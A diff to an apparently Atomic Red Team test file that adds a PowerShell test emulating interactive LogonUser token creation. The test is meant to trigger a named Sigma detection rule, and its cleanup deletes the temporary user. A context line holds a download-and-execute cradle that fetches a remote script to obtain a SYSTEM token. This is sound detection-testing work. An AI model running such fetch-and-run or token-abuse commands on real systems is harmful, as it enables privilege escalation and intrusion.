@@ -27,3 +27,33 @@ atomic_tests:
     command: |-
       iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/TokenManipulation/Get-WinlogonTokenSystem.ps1');Get-WinLogonTokenSystem
     name: powershell    
+- name: Interactive Logon with LogonUser (Advapi) from PowerShell for a Different Local User
+  auto_generated_guid: c7818604-9695-4d21-b8cf-1c780d734627
+  description: |
+    Emulates the use of the `LogonUser` API with the interactive logon type, as done by tools such as RunasCs to run code as another user. The test creates a temporary local user
+    with a random password, calls `LogonUser` with `LOGON32_LOGON_INTERACTIVE` from PowerShell, which generates Security event 4624 with logon type 2, the `Advapi` logon process
+    and `powershell.exe` as the process, then closes the token and deletes the user. It must run as a local or domain user (not SYSTEM) so the subject SID is a user SID.
+    The existing tests use `CreateProcessWithToken` or token duplication.
+    Exercises the Sigma rule "Potential Token Creation Via Interactive Logon From Uncommon Process" (id 22997009-4e40-4807-a118-01586f37af92).
+    References: https://github.com/elastic/detection-rules/blob/f4ef34b1c996da53880053dd497ca546c1b0bbfa/rules/windows/privilege_escalation_make_token_local.toml and https://www.elastic.co/blog/how-attackers-abuse-access-token-manipulation
+  supported_platforms:
+  - windows
+  input_arguments:
+    user_name:
+      description: Name of the temporary local user.
+      type: string
+      default: atomic_logon_user
+  executor:
+    command: |
+      $chars = (48..57) + (65..90) + (97..122)
+      $password = (-join ($chars | Get-Random -Count 20 | ForEach-Object { [char]$_ })) + "aA1!"
+      New-LocalUser -Name "#{user_name}" -Password (ConvertTo-SecureString $password -AsPlainText -Force) -Description "Atomic Red Team test user" | Out-Null
+      Add-Type -Namespace Atomic -Name Advapi -MemberDefinition '[DllImport("advapi32.dll", SetLastError = true, CharSet = CharSet.Unicode)] public static extern bool LogonUser(string user, string domain, string password, int logonType, int provider, out IntPtr token); [DllImport("kernel32.dll")] public static extern bool CloseHandle(IntPtr handle);'
+      $token = [IntPtr]::Zero
+      $ok = [Atomic.Advapi]::LogonUser("#{user_name}", ".", $password, 2, 0, [ref]$token)
+      Write-Host "LogonUser returned $ok"
+      if ($ok) { [Atomic.Advapi]::CloseHandle($token) | Out-Null }
+    cleanup_command: |
+      Remove-LocalUser -Name "#{user_name}" -ErrorAction Ignore
+    name: powershell
+    elevation_required: true
